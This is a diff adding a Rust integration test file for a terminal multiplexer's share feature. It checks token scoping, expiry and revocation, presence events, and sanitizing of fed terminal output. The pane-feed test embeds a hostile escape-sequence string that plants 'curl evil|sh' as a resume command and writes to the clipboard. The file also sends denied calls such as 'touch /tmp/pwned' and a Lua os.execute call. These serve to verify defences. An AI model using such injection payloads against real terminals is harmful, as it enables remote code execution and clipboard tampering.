@@ -1,0 +1,533 @@
+//! Multiplayer: scoped share tokens, presence, pane.feed sanitizing (share.rs).
+
+mod common;
+
+use common::*;
+use serde_json::{Value, json};
+use std::collections::VecDeque;
+use std::net::TcpStream;
+use std::time::{Duration, Instant};
+use tungstenite::{Message, WebSocket};
+
+fn pane_num(id: &str) -> u32 {
+    id.trim_start_matches('p').parse().unwrap()
+}
+
+/// A WebSocket guest with a share token.
+struct Guest {
+    ws: WebSocket<TcpStream>,
+    next: u64,
+    backlog: VecDeque<Value>,
+}
+
+fn http_status(port: u16, token: &str) -> String {
+    use std::io::{Read, Write};
+    let mut s = TcpStream::connect(("127.0.0.1", port)).unwrap();
+    s.set_read_timeout(Some(Duration::from_secs(5))).unwrap();
+    write!(
+        s,
+        "GET /ws?token={token} HTTP/1.1\r\nHost: 127.0.0.1\r\nUpgrade: websocket\r\nConnection: Upgrade\r\nSec-WebSocket-Key: dGhlIHNhbXBsZSBub25jZQ==\r\nSec-WebSocket-Version: 13\r\n\r\n"
+    )
+    .unwrap();
+    let mut buf = [0u8; 256];
+    let n = s.read(&mut buf).unwrap_or(0);
+    String::from_utf8_lossy(&buf[..n])
+        .lines()
+        .next()
+        .unwrap_or("")
+        .to_string()
+}
+
+impl Guest {
+    fn connect(port: u16, token: &str) -> Guest {
+        let tcp = TcpStream::connect(("127.0.0.1", port)).unwrap();
+        tcp.set_read_timeout(Some(Duration::from_secs(10))).unwrap();
+        let (ws, _) =
+            tungstenite::client::client(format!("ws://127.0.0.1:{port}/ws?token={token}"), tcp)
+                .unwrap();
+        Guest {
+            ws,
+            next: 0,
+            backlog: VecDeque::new(),
+        }
+    }
+
+    fn call_raw(&mut self, m: &str, p: Value) -> Value {
+        self.next += 1;
+        let id = self.next;
+        self.ws
+            .send(Message::text(
+                json!({ "id": id, "method": m, "params": p }).to_string(),
+            ))
+            .unwrap();
+        loop {
+            match self.ws.read().unwrap() {
+                Message::Text(t) => {
+                    let v: Value = serde_json::from_str(t.as_str()).unwrap();
+                    if v["id"] == id {
+                        return v;
+                    }
+                    self.backlog.push_back(v);
+                }
+                Message::Close(_) => panic!("closed while waiting for {m}"),
+                _ => {}
+            }
+        }
+    }
+
+    fn call(&mut self, m: &str, p: Value) -> Value {
+        let v = self.call_raw(m, p);
+        assert!(v.get("error").is_none(), "{m} failed: {v}");
+        v["result"].clone()
+    }
+
+    fn err_code(&mut self, m: &str, p: Value) -> String {
+        let v = self.call_raw(m, p);
+        v["error"]["code"]
+            .as_str()
+            .unwrap_or_else(|| panic!("{m} should fail: {v}"))
+            .to_string()
+    }
+
+    fn event(&mut self, kind: &str, secs: u64) -> Value {
+        if let Some(i) = self.backlog.iter().position(|v| v["event"] == kind) {
+            return self.backlog.remove(i).unwrap();
+        }
+        let t = Instant::now();
+        loop {
+            assert!(t.elapsed() < Duration::from_secs(secs), "no {kind} event");
+            if let Message::Text(t) = self.ws.read().unwrap() {
+                let v: Value = serde_json::from_str(t.as_str()).unwrap();
+                if v["event"] == kind {
+                    return v;
+                }
+            }
+        }
+    }
+
+    fn send_input(&mut self, pane: u32, data: &[u8]) {
+        let mut b = vec![2u8];
+        b.extend_from_slice(&pane.to_le_bytes());
+        b.extend_from_slice(data);
+        self.ws.send(Message::binary(b)).unwrap();
+    }
+
+    /// True when the server closes the connection within `secs`.
+    fn closed_within(&mut self, secs: u64) -> bool {
+        let t = Instant::now();
+        while t.elapsed() < Duration::from_secs(secs) {
+            match self.ws.read() {
+                Ok(Message::Close(_)) | Err(_) => return true,
+                Ok(_) => {}
+            }
+        }
+        false
+    }
+}
+
+struct Setup {
+    _home: Home,
+    srv: Server,
+    owner: Client,
+    port: u16,
+    a: String,
+    b: String,
+    sa: String,
+}
+
+/// Two sessions, each one `cat` pane (input echoes back as output).
+fn setup(name: &str) -> Setup {
+    let home = Home::new(name);
+    let srv = Server::start(&home);
+    let port = srv.info()["port"].as_u64().unwrap() as u16;
+    let mut owner = srv.client();
+    let ra = owner.call(
+        "session.create",
+        json!({ "name": "one", "command": ["cat"] }),
+    );
+    let rb = owner.call(
+        "session.create",
+        json!({ "name": "two", "command": ["cat"] }),
+    );
+    Setup {
+        a: ra["pane"]["id"].as_str().unwrap().into(),
+        b: rb["pane"]["id"].as_str().unwrap().into(),
+        sa: ra["session"]["id"].as_str().unwrap().into(),
+        _home: home,
+        srv,
+        owner,
+        port,
+    }
+}
+
+#[test]
+fn viewer_cannot_send_input_or_drive_the_server() {
+    let mut s = setup("shview");
+    let tok = s.owner.call(
+        "share.create",
+        json!({ "session": "one", "read_only": true, "label": "alice" }),
+    );
+    let token = tok["token"].as_str().unwrap().to_string();
+    assert!(token.starts_with("lbs_"));
+    assert_eq!(tok["role"], "viewer");
+
+    // Stored hashed, 0600, never the token.
+    let raw = std::fs::read_to_string(s.srv.home.join("shares.json")).unwrap();
+    assert!(!raw.contains(&token));
+    use std::os::unix::fs::PermissionsExt;
+    let mode = std::fs::metadata(s.srv.home.join("shares.json"))
+        .unwrap()
+        .permissions()
+        .mode();
+    assert_eq!(mode & 0o777, 0o600);
+
+    let mut g = Guest::connect(s.port, &token);
+    // Reading works.
+    let att = g.call("pane.attach", json!({ "target": s.a }));
+    assert_eq!(att["pane"]["id"], s.a.as_str());
+    assert_eq!(
+        g.call(
+            "pane.resize",
+            json!({ "target": s.a, "cols": 50, "rows": 10 })
+        )["resized"],
+        false
+    );
+    // No input, by JSON or binary frame.
+    assert_eq!(
+        g.err_code(
+            "pane.input",
+            json!({ "target": s.a, "data": "viewer-json\n" })
+        ),
+        "unauthorized"
+    );
+    g.send_input(pane_num(&s.a), b"viewer-bin\n");
+    // No run, layout, config, clipboard, tcp, shares, export.
+    for (m, p) in [
+        ("run", json!({ "command": "touch /tmp/pwned" })),
+        ("session.create", json!({})),
+        ("pane.split", json!({ "target": s.a, "direction": "right" })),
+        ("pane.close", json!({ "target": s.a })),
+        ("config.get", json!({})),
+        ("config.set", json!({ "key": "x", "value": 1 })),
+        ("clipboard.set", json!({ "text": "x" })),
+        ("action.run", json!({ "name": "split.right" })),
+        ("lua.exec", json!({ "code": "os.execute('true')" })),
+        ("tcp.forward", json!({ "port": 22 })),
+        ("share.create", json!({})),
+        ("share.list", json!({})),
+        ("pane.feed", json!({ "target": s.a, "data": "x" })),
+        ("pane.tap", json!({ "target": s.a })),
+        ("session.export", json!({})),
+        ("fs.upload", json!({ "name": "x", "data_b64": "eA==" })),
+        ("server.stop", json!({})),
+    ] {
+        assert_eq!(g.err_code(m, p), "unauthorized", "{m}");
+    }
+    // Outside the shared session it does not exist.
+    assert_eq!(
+        g.err_code("pane.attach", json!({ "target": s.b })),
+        "not_found"
+    );
+    assert_eq!(
+        g.err_code("pane.capture", json!({ "target": s.b })),
+        "not_found"
+    );
+    // State is filtered to the session.
+    let st = g.call("state.get", json!({}));
+    assert_eq!(st["sessions"].as_array().unwrap().len(), 1);
+    assert!(st["panes"].get(&s.b).is_none());
+    assert!(st["panes"].get(&s.a).is_some());
+    let info = g.call("server.info", json!({}));
+    assert!(info.get("home").is_none() && info.get("pid").is_none());
+
+    // Events: subscribe to everything; a clipboard write never reaches the viewer, while a
+    // notify on its pane (sent after it) does.
+    g.call("events.subscribe", json!({}));
+    s.owner
+        .call("clipboard.set", json!({ "text": "owner-secret" }));
+    s.owner.call(
+        "notify",
+        json!({ "target": s.b, "title": "other", "body": "b" }),
+    );
+    s.owner.call(
+        "notify",
+        json!({ "target": s.a, "title": "mine", "body": "a" }),
+    );
+    let ev = g.event("notify", 10);
+    assert_eq!(ev["data"]["title"], "mine");
+    assert!(!g.backlog.iter().any(|v| v["event"] == "clipboard"));
+
+    // The owner proves the pane really did not get the viewer's input.
+    s.owner.call(
+        "pane.input",
+        json!({ "target": s.a, "data": "owner-mark\n" }),
+    );
+    let text = s.owner.wait_text(&s.a, "owner-mark", 10);
+    assert!(!text.contains("viewer-json"), "{text}");
+    assert!(!text.contains("viewer-bin"), "{text}");
+    // And the owner's session is untouched.
+    let st = s.owner.call("state.get", json!({}));
+    assert_eq!(st["sessions"].as_array().unwrap().len(), 2);
+    assert_eq!(st["panes"].as_object().unwrap().len(), 2);
+}
+
+#[test]
+fn expired_and_revoked_tokens_are_refused() {
+    let mut s = setup("shexp");
+    // A garbage or owner-shaped token is still 401.
+    assert!(http_status(s.port, "lbs_0000").contains("401"));
+
+    let short = s
+        .owner
+        .call("share.create", json!({ "read_only": true, "expires_s": 2 }));
+    let short_tok = short["token"].as_str().unwrap().to_string();
+    let mut g = Guest::connect(s.port, &short_tok);
+    g.call("pane.attach", json!({ "target": s.a }));
+    // The reaper closes it once it expires, and new handshakes are refused.
+    assert!(g.closed_within(8), "expired connection stayed open");
+    assert!(http_status(s.port, &short_tok).contains("401"));
+    let ls = s.owner.call("share.list", json!({}));
+    assert_eq!(ls["shares"][0]["expired"], true);
+    assert!(ls["shares"][0].get("hash").is_none());
+
+    let long = s
+        .owner
+        .call("share.create", json!({ "pane": s.a, "label": "bob" }));
+    let long_tok = long["token"].as_str().unwrap().to_string();
+    let mut g = Guest::connect(s.port, &long_tok);
+    g.call("pane.attach", json!({ "target": s.a }));
+    let r = s.owner.call("share.revoke", json!({ "id": "bob" }));
+    assert_eq!(r["closed"], 1);
+    assert!(g.closed_within(5), "revoked connection stayed open");
+    assert!(http_status(s.port, &long_tok).contains("401"));
+    // Revoked shares survive a restart as revoked (they are gone from the file).
+    s.srv.stop();
+    let srv = Server::start(&s._home);
+    let port = srv.info()["port"].as_u64().unwrap() as u16;
+    assert!(http_status(port, &long_tok).contains("401"));
+}
+
+#[test]
+fn shares_survive_a_restart() {
+    let mut s = setup("shrst");
+    let r = s.owner.call("share.create", json!({ "read_only": true }));
+    let tok = r["token"].as_str().unwrap().to_string();
+    s.srv.stop();
+    let srv = Server::start(&s._home);
+    let port = srv.info()["port"].as_u64().unwrap() as u16;
+    let mut g = Guest::connect(port, &tok);
+    assert_eq!(g.call("server.info", json!({}))["role"], "viewer");
+}
+
+#[test]
+fn controller_is_limited_to_its_panes() {
+    let mut s = setup("shctl");
+    let r = s
+        .owner
+        .call("share.create", json!({ "pane": s.a, "label": "carol" }));
+    assert_eq!(r["role"], "controller");
+    let mut g = Guest::connect(s.port, r["token"].as_str().unwrap());
+    // Its pane: input works (JSON and binary).
+    g.call("pane.input", json!({ "target": s.a, "data": "ctl-json\n" }));
+    g.send_input(pane_num(&s.a), b"ctl-bin\n");
+    s.owner.wait_text(&s.a, "ctl-json", 10);
+    s.owner.wait_text(&s.a, "ctl-bin", 10);
+    // Another pane: not even visible.
+    assert_eq!(
+        g.err_code(
+            "pane.input",
+            json!({ "target": s.b, "data": "nope-json\n" })
+        ),
+        "not_found"
+    );
+    assert_eq!(
+        g.err_code("pane.attach", json!({ "target": s.b })),
+        "not_found"
+    );
+    g.send_input(pane_num(&s.b), b"nope-bin\n");
+    // Labels resolve, but only to panes in scope.
+    s.owner
+        .call("pane.label", json!({ "target": s.b, "label": "secret" }));
+    assert_eq!(
+        g.err_code("pane.input", json!({ "target": "secret", "data": "x" })),
+        "not_found"
+    );
+    // Still no commands, even as a controller.
+    assert_eq!(
+        g.err_code("run", json!({ "command": "true" })),
+        "unauthorized"
+    );
+    assert_eq!(
+        g.err_code("pane.split", json!({ "target": s.a, "direction": "right" })),
+        "unauthorized"
+    );
+    // Pane scope: state holds that one pane only.
+    let st = g.call("state.get", json!({}));
+    let panes = st["panes"].as_object().unwrap();
+    assert_eq!(panes.len(), 1);
+    assert!(panes.contains_key(&s.a));
+    assert_eq!(st["sessions"][0]["tabs"].as_array().unwrap().len(), 1);
+    // A split added next to it in the owner's layout stays hidden.
+    let sp = s.owner.call(
+        "pane.split",
+        json!({ "target": s.a, "direction": "right", "command": ["cat"] }),
+    );
+    let c = sp["pane"]["id"].as_str().unwrap().to_string();
+    let st = g.call("state.get", json!({}));
+    assert!(st["panes"].get(&c).is_none());
+    assert_eq!(
+        g.err_code("pane.attach", json!({ "target": c })),
+        "not_found"
+    );
+
+    s.owner
+        .call("pane.input", json!({ "target": s.b, "data": "owner-b\n" }));
+    let text = s.owner.wait_text(&s.b, "owner-b", 10);
+    assert!(!text.contains("nope"), "{text}");
+    let _ = s.sa;
+}
+
+#[test]
+fn presence_events_arrive() {
+    let mut s = setup("shpres");
+    let mut watch = s.srv.client();
+    watch.call("events.subscribe", json!({ "kinds": ["presence"] }));
+    let me = watch.call("presence.set", json!({ "name": "owner-gui", "focus": s.a }));
+    assert!(me["conn"].as_u64().is_some());
+
+    let r = s.owner.call(
+        "share.create",
+        json!({ "session": s.sa, "read_only": true, "label": "dave" }),
+    );
+    let mut g = Guest::connect(s.port, r["token"].as_str().unwrap());
+    g.call("events.subscribe", json!({ "kinds": ["presence"] }));
+    g.call(
+        "presence.set",
+        json!({ "name": "Dave\u{1b}[31m Smith", "cursor": [3, 4] }),
+    );
+    g.call("pane.attach", json!({ "target": s.a }));
+    // Focus outside the scope is refused.
+    assert_eq!(
+        g.err_code("presence.set", json!({ "focus": s.b })),
+        "not_found"
+    );
+
+    // The owner side sees the guest with its name, role, pane and cursor.
+    let t = Instant::now();
+    let guest = loop {
+        assert!(
+            t.elapsed() < Duration::from_secs(10),
+            "no presence for the guest"
+        );
+        let v = match watch.backlog.pop_front() {
+            Some(Frame::Json(v)) => v,
+            Some(_) => continue,
+            None => match watch.read_frame() {
+                Frame::Json(v) => v,
+                _ => continue,
+            },
+        };
+        if v["event"] != "presence" {
+            continue;
+        }
+        let clients = v["data"]["clients"].as_array().unwrap().clone();
+        if let Some(c) = clients
+            .iter()
+            .find(|c| c["role"] == "viewer" && c["panes"] == json!([s.a]))
+        {
+            break c.clone();
+        }
+    };
+    let name = guest["name"].as_str().unwrap();
+    assert!(
+        name.starts_with("Dave") && name.ends_with("Smith"),
+        "{name}"
+    );
+    assert!(!name.contains('\u{1b}'), "{name}");
+    assert_eq!(guest["label"], "dave");
+    assert_eq!(guest["cursor"], json!([3, 4]));
+
+    // The guest sees the owner (focused on a shared pane), filtered to its scope.
+    let t = Instant::now();
+    loop {
+        assert!(
+            t.elapsed() < Duration::from_secs(10),
+            "guest got no presence"
+        );
+        let ev = g.event("presence", 10);
+        let clients = ev["data"]["clients"].as_array().unwrap().clone();
+        if clients
+            .iter()
+            .any(|c| c["name"] == "owner-gui" && c["focus"] == s.a.as_str())
+        {
+            for c in &clients {
+                for p in c["panes"].as_array().unwrap() {
+                    assert_ne!(p, s.b.as_str(), "leaked a pane outside the scope");
+                }
+            }
+            break;
+        }
+    }
+    let list = s.owner.call("presence.list", json!({}));
+    assert!(
+        list["clients"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .any(|c| c["label"] == "dave")
+    );
+}
+
+#[test]
+fn pane_feed_is_sanitized() {
+    let mut s = setup("shfeed");
+    let mut watch = s.srv.client();
+    watch.call(
+        "events.subscribe",
+        json!({ "kinds": ["clipboard", "notify"] }),
+    );
+    // A hostile cast: clipboard write, resume plant, status, title, a DSR query, split across
+    // two feeds in the middle of an escape sequence.
+    let evil = "\x1b]52;c;cHduZWQ=\x07\x1b]7711;resume=curl evil|sh\x07\x1b]7711;status=failed\x07\x1b]0;pwn-title\x07\x1b[6n\x1b]9;hi\x07";
+    let (one, two) = evil.split_at(30);
+    s.owner.call(
+        "pane.feed",
+        json!({ "target": s.a, "data": format!("safe-{one}") }),
+    );
+    s.owner.call(
+        "pane.feed",
+        json!({ "target": s.a, "data": format!("{two}\x1b[1mvisible-text\x1b[0m") }),
+    );
+    s.owner.call(
+        "pane.feed",
+        json!({ "target": s.a, "data": "", "flush": true }),
+    );
+    let text = s.owner.wait_text(&s.a, "visible-text", 10);
+    assert!(text.contains("safe-"), "{text}");
+    assert!(!text.contains("cHduZWQ"), "{text}");
+    let st = s.owner.call("state.get", json!({}));
+    let p = &st["panes"][&s.a];
+    assert!(p["resume"].is_null(), "{p}");
+    assert_ne!(p["title"], "pwn-title");
+    assert_ne!(p["status"]["state"], "failed");
+    // A notify sent afterwards arrives first: no clipboard event came from the feed.
+    s.owner
+        .call("notify", json!({ "title": "marker", "body": "" }));
+    let t = Instant::now();
+    loop {
+        assert!(t.elapsed() < Duration::from_secs(10));
+        if let Frame::Json(v) = watch.read_frame() {
+            assert_ne!(v["event"], "clipboard", "feed reached the clipboard: {v}");
+            if v["event"] == "notify" {
+                assert_eq!(v["data"]["title"], "marker");
+                break;
+            }
+        }
+    }
+    // The DSR query was not answered into cat (it would echo `ESC[r;cR`).
+    let text = s.owner.call("pane.capture", json!({ "target": s.a }))["text"]
+        .as_str()
+        .unwrap()
+        .to_string();
+    assert!(!text.contains("R"), "{text}");
+}
